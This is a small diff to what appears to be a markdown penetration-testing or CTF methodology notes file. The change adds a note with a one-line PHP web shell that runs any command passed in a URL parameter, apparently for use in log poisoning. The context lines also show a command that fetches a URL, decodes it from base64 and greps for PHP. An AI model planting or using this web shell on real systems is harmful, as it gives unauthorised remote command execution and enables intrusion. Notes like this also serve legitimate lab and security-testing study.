@@ -494,6 +494,12 @@ curl -s "URL" | base64 -d | grep -i "<?php"
 > [!SUCCESS]  
 > Confirm the actual behavior matches expectations before moving to next steps.
 
+
+>[!NOTE] use this if normal php command breaks log 
+```
+<?php if(isset($_GET['cx'])) { system($_GET['cx']); } ?>
+
+```
 ---
 
 # 🧹 05 — CLEANUP
